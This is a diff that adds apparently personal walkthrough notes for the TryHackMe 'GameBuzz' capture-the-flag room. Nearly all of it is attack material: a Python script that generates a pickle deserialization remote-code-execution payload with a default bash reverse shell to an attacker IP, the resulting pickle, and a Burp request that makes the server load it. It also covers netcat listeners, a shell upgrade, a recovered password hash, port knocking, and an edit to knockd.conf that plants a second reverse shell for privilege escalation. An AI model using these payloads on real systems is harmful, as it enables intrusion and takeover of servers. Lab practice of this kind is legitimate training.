@@ -1,0 +1,143 @@
+GameBuzz: TryHackMe: 
+-------------------------------------------------------------------------
+TechMafia URL: https://www.youtube.com/watch?v=mnCXfpAya3c
+-------------------------------------------------------------------------
+
+TechMafia Does 2 nmap scans for ssh ports, 
+gobuster/hydra for network scanning-related vulnerabilities
+
+-------------------------------------------------------------------------
+URL2DumpCONF_FILE: dev.incognito.com/secret/upload/ 
+File Chooser Web Driver Agent
+--------------------------------------------------------------------------
+
+--------------------------------------------------------------------------
+--------------------------- pickle.py -------------------------------------
+--------------------------------------------------------------------------
+
+#!/usr/bin/python
+#
+# Pickle deserialization RCE payload.
+# To be invoked with command to execute at it's first parameter.
+# Otherwise, the default one will be used.
+
+import cPickle
+import sys, os
+import base64
+
+DEFAULT_COMMAND = "bash -c 'bash -i >& /dev/tcp/<AttackBoxIPv4Addr>/1234 0>&1'"
+COMMAND = sys.argv[1] if len(sys.argv) > 1 else DEFAULT_COMMAND
+
+class PickleRce(object):
+    def __reduce__(self):
+        return (os.system,(COMMAND,))
+
+print(base64.b64encode(cPickle.dumps(PickleRce()) ) )
+
+------------------------ end of pickle.py ----------------------------------
+----------------------------------------------------------------------------
+
+$ python pickle.py > final.pkl
+$ cat final.pkl
+
+--------------------------------------------------------------------------
+---------- final.pkl -------------------------------------------------------
+--------------------------------------------------------------------------
+cposix
+system
+p1
+(S"bash -c 'bash -i >& /dev/tcp/<AttackerIPv4Addr>/1234 0>&1'"
+p2
+tRp3
+.
+
+--------------------------------------------------------------------------
+----------------------------- end of final.pkl ---------------------------
+--------------------------------------------------------------------------
+
+-----------------------------------------------------------------------------------
+Burp Suite Repeater Request ---------------------------------------------------
+---------------------------------------------------------------------------
+1. Catch the HTTP Request using Burp Suite Proxy
+2. POST /fetch request Spoofed Redirect to using TCP nc redirect
+ 
+---------------------------------------------------------------------------
+POST /fetch HTTP/1.1
+Host: <AttackBoxIPv4Address>
+User-Agent: Mozilla/5.0 ; Linux x86_64; fw:78.0; Gecko/20100100 Firefox/70.0
+Accept: */*
+Accept-Language: en-US, en; q=0.5
+Accept-Encoding: gzip, deflate
+Content-Type: application/json
+X-Requested-With: XMLHTTPRequest
+Content-Length: 42
+Origin: http://<AttackBoxIPv4Address>
+Connection: close
+Referer: http://<AttackBoxIPv4Address>
+
+{
+  "object": "/var/upload/final.pkl"
+} 
+------------------------------------- end Step 2 -----------------------
+-------------------------------------------------------------------------
+-------------------------------------------------------------------------
+
+* Needed: 
+- 2 Terminals, 
+   -- 1 for nc -nlvp 1234 command execution, 
+      and pty spawn shell bash command python
+      www-data@incognito:/$ python3 -c 'import pty;pty.spawn("/bin/bash");' 
+      ....................$ export TERM=xterm; cat "/etc/pam.d/su"; 
+                            su dev2; cd "/var/"; ls -al;
+                            cd mail; ls -al; cat dev1;     
+   -- 1 for later...
+
+"cat dev1;" 
+(i) dev1 password: dc647eb65e6711e155375218212b3964
+
+"su dev1;": Permission denied
+
+dev2@incognito:/var/mail$ "cat /etc/knockd.conf";
+
+--------------------------------------------------------------------------
+2ND Terminal: 
+--------------------------------------------------------------------------
+verify the /etc/hosts file before proceeding has the following information: 
+
+"<AttackBoxIPv4Addr> incognito.com dev.incognito.com"
+
+--------------------------------------------------------------------------
+------------------ Back to Shell Commands 2nd Terminal -------------------
+--------------------------------------------------------------------------
+
+$ knock incognito.com 5020 6120 7340
+$ nmap incognito.com -p 22 
+$ ssh dev1@incognito.com
+
+dev1@incognito:~$ cd /etc/
+               /etc/$ sudo -l
+                      dc647eb65e6711e155375218212b3964
+                      find knockd.conf
+               "/etc/knockd.conf"
+                      nano /etc/knockd.conf
+
+-------------------------------------------------------------------------
+Replace the [openSSH] 
+ command = bash -c '/bin/bash -i >& /dev/tcp/<AttackerIPv4Addr>/9001 0>&1'
+
+-------------------------------------------------------------------------
+----------------------- Leave All ELSE UNCHANGED ------------------------                     
+-------------------------------------------------------------------------
+--------------------------- end of  knockd.conf -------------------------
+---------------------------------------------------------------------------
+--------------------------------------------------------------------------
+--------------------------------------------------------------------------
+----------------------- Final Step --------------------------------------
+Terminate the 2nd shell not running "dev1@incognito.com" User Shell. Then,
+
+Create 2 additional Shells. 
+       Shell 2. nc -nlvp 9001
+       Shell 3. sudo knock incognito.com 5020 6120 7340
+                [kali password (?)]
+---------------------------------------------------------------------------
+  
